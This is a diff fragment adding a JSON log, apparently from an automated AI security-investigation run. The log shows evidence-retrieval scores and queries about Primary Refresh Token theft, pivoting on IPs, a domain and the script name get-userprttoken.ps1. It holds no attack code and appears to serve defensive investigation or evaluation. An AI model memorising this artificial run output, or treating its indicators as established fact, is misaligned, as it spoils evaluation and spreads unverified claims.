+              "score": 3.109
+            },
+            {
+              "evidence_id": "E0047",
+              "score": 3.1089
+            },
+            {
+              "evidence_id": "E0059",
+              "score": 3.1089
+            },
+            {
+              "evidence_id": "E0031",
+              "score": 3.1085
+            },
+            {
+              "evidence_id": "E0004",
+              "score": 3.0761
+            },
+            {
+              "evidence_id": "E0018",
+              "score": 3.0742
+            },
+            {
+              "evidence_id": "E0020",
+              "score": 3.0742
+            },
+            {
+              "evidence_id": "E0024",
+              "score": 3.0738
+            },
+            {
+              "evidence_id": "E0022",
+              "score": 3.073
+            },
+            {
+              "evidence_id": "E0009",
+              "score": 3.0643
+            },
+            {
+              "evidence_id": "E0051",
+              "score": 3.0405
+            },
+            {
+              "evidence_id": "E0063",
+              "score": 3.0405
+            },
+            {
+              "evidence_id": "E0036",
+              "score": 3.0404
+            },
+            {
+              "evidence_id": "E0025",
+              "score": 3.0366
+            },
+            {
+              "evidence_id": "E0026",
+              "score": 3.0365
+            },
+            {
+              "evidence_id": "E0055",
+              "score": 3.0364
+            },
+            {
+              "evidence_id": "E0030",
+              "score": 3.0361
+            },
+            {
+              "evidence_id": "E0057",
+              "score": 3.036
+            },
+            {
+              "evidence_id": "E0028",
+              "score": 3.0359
+            },
+            {
+              "evidence_id": "E0043",
+              "score": 3.0356
+            },
+            {
+              "evidence_id": "E0045",
+              "score": 3.0351
+            },
+            {
+              "evidence_id": "E0065",
+              "score": 3.0032
+            },
+            {
+              "evidence_id": "E0041",
+              "score": 2.4806
+            },
+            {
+              "evidence_id": "E0042",
+              "score": 2.4806
+            },
+            {
+              "evidence_id": "E0056",
+              "score": 2.4776
+            },
+            {
+              "evidence_id": "E0044",
+              "score": 2.4776
+            },
+            {
+              "evidence_id": "E0029",
+              "score": 2.4775
+            }
+          ],
+          "action_type": "query_evidence",
+          "original_query_intent": "search for evidence cards mentioning \"Primary Refresh Token\" or \"PRT\" across all arrived windows",
+          "cleaned_query_intent": "search for evidence cards mentioning \"Primary Refresh Token\" or \"PRT\" across all arrived windows"
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_expand_entity_graph_neighborhood",
+          "action_type": "expand_entity",
+          "merged_from_inspect_evidence": false,
+          "seed_evidence_ids": [
+            "E0001",
+            "E0002",
+            "E0003",
+            "E0004",
+            "E0005",
+            "E0006",
+            "E0007",
+            "E0008",
+            "E0009",
+            "E0010",
+            "E0011",
+            "E0012",
+            "E0013",
+            "E0014",
+            "E0015",
+            "E0016",
+            "E0017",
+            "E0018",
+            "E0019",
+            "E0020",
+            "E0021",
+            "E0022",
+            "E0023",
+            "E0024",
+            "E0025",
+            "E0026",
+            "E0028",
+            "E0030",
+            "E0031",
+            "E0033",
+            "E0035",
+            "E0036",
+            "E0039",
+            "E0040",
+            "E0043",
+            "E0045",
+            "E0047",
+            "E0048",
+            "E0050",
+            "E0051",
+            "E0052",
+            "E0053",
+            "E0054",
+            "E0055",
+            "E0057",
+            "E0058",
+            "E0059",
+            "E0062",
+            "E0063",
+            "E0068"
+          ],
+          "pivot_entities": [
+            "user",
+            "//vectorsandarrows.com",
+            "/all",
+            "99.83.111.100",
+            "/set",
+            "107.224.99.179",
+            "//security.microsoft.com/threatanalytics3/05658b6c-dc62-496d-ad3c-c6a795a33c27/analystreport",
+            "//security.microsoft.com/threatanalytics3/c6674205-df28-453a-9e42-0010b7979bdd/overview",
+            "//secur",
+            "//vnevado-jumpv"
+          ],
+          "selected_evidence_ids": [
+            "E0022",
+            "E0036",
+            "E0004",
+            "E0012",
+            "E0009",
+            "E0013",
+            "E0011",
+            "E0014",
+            "E0017",
+            "E0018",
+            "E0023",
+            "E0025",
+            "E0019",
+            "E0028",
+            "E0024",
+            "E0007",
+            "E0005",
+            "E0002",
+            "E0030",
+            "E0008",
+            "E0020",
+            "E0010",
+            "E0015",
+            "E0001",
+            "E0003",
+            "E0026",
+            "E0031",
+            "E0016",
+            "E0033",
+            "E0006",
+            "E0021",
+            "E0035"
+          ],
+          "explicit_evidence_ids": [],
+          "allowed_explicit_evidence_ids": [],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "expand_entity get-userprttoken.ps1",
+          "cleaned_query_intent": "get-userprttoken.ps1"
+        }
+      ]
+    },
+    "latency_sec": 744.8278214931488
+  }
+}
